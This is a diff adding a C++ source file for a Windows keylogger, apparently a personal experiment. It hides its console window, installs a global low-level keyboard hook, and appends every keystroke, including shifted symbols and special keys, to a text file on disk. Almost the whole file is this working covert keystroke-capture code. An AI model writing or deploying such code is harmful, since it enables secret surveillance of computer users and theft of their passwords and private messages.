@@ -1,0 +1,130 @@
+#pragma comment(lib, "User32")
+
+#include <fstream>
+#include <iostream>
+#include <windows.h>
+
+LRESULT CALLBACK KeyboardProc(int, WPARAM, LPARAM);
+
+int main() {
+    // Hide Console Window
+    ShowWindow(GetConsoleWindow(), SW_HIDE);
+    
+    // Variables
+    HHOOK kHook = SetWindowsHookEx(WH_KEYBOARD_LL, KeyboardProc, nullptr, 0);
+    MSG msg = {};
+    
+    // Section Header in File
+    std::ofstream fout("Output.txt", std::ios::app);
+    fout << std::endl << std::endl << "/********** New Session **********/" << std::endl << std::endl;
+    fout.close();
+    
+    // Message Loop
+    while (GetMessage(&msg, nullptr, 0, 0) > 0)
+        std::cout << "";
+    
+    // Unhook Keyboard
+    UnhookWindowsHookEx(kHook);
+    
+    // Return
+    return 0;
+}
+
+LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
+    if (nCode > -1 && wParam == WM_KEYDOWN) {
+        // Get Virtual Key Code
+        unsigned char character = ((KBDLLHOOKSTRUCT*)lParam)->vkCode;
+        
+        // Output
+        std::ofstream fout("C:\\Users\\KMcGill\\Desktop\\Experiments\\Output.txt", std::ios::app);
+        
+        if (character == 8)
+            fout << "%BACKSPACE% ";
+        else if (character == 9)
+            fout << "%TAB% ";
+        else if (character == 13)
+            fout << std::endl;
+        else if (character == 27)
+            fout << "%ESCAPE% ";
+        else if (character == 32)
+            fout << " ";
+        else if (character == 33)
+            fout << "%PAGE UP% ";
+        else if (character == 34)
+            fout << "%PAGE DOWN% ";
+        else if (character == 35)
+            fout << "%END% ";
+        else if (character == 36)
+            fout << "%HOME% ";
+        else if (character == 37)
+            fout << "%LEFT ARROW% ";
+        else if (character == 38)
+            fout << "%UP ARROW% ";
+        else if (character == 39)
+            fout << "%RIGHT ARROW% ";
+        else if (character == 40)
+            fout << "%DOWN ARROW% ";
+        else if (character == 46)
+            fout << "%DELETE% ";
+        else if (character == 48)
+            fout << (char)(character - !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 7);
+        else if (character == 49)
+            fout << (char)(character - !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 16);
+        else if (character == 50)
+            fout << (char)(character - !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 14);
+        else if (character > 50 && character < 54)
+            fout << (char)(character - !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 16);
+        else if (character == 54)
+            fout << (char)(character - !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 40);
+        else if (character == 55)
+            fout << (char)(character - !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 17);
+        else if (character == 56)
+            fout << (char)(character - !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 14);
+        else if (character == 57)
+            fout << (char)(character - !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 17);
+        else if (character > 64 && character < 91)
+            fout << (char)(character + (!(GetKeyState(VK_SHIFT) & 0x8000) && !GetKeyState(VK_CAPITAL) & 0x0001) * 32);
+        else if (character > 95 && character < 106)
+            fout << (char)(character - 48);
+        else if (character == 106)
+            fout << "* ";
+        else if (character == 107)
+            fout << "+ ";
+        else if (character == 109)
+            fout << "- ";
+        else if (character == 110)
+            fout << ". ";
+        else if (character == 111)
+            fout << "/ ";
+        else if (character == 160 || character == 161)
+            fout << "%SHIFT% ";
+        else if (character == 162 || character == 163)
+            fout << "%CONTROL% ";
+        else if (character == 164 || character == 165)
+            fout << "%ALT% ";
+        else if (character == 186)
+            fout << (char)(character - 127 - !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 1);
+        else if (character == 187)
+            fout << (char)(character - 126 - !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 18);
+        else if (character == 188)
+            fout << (char)(character - 144 + !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 16);
+        else if (character == 189)
+            fout << (char)(character - 144 + !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 50);
+        else if (character == 190)
+            fout << (char)(character - 144 + !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 16);
+        else if (character == 191)
+            fout << (char)(character - 144 + !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 16);
+        else if (character == 192)
+            fout << (char)(character - 96 + !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 30);
+        else if (character > 218 && character < 222)
+            fout << (char)(character - 128 + !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 32);
+        else if (character == 222)
+            fout << (char)(character - 183 - !(!(GetKeyState(VK_SHIFT) & 0x8000)) * 5);
+    
+        // Save Output
+        fout.close();
+    }
+    
+    // Allow Other Processes to Take Over
+    return CallNextHookEx(nullptr, nCode, wParam, lParam);
+}
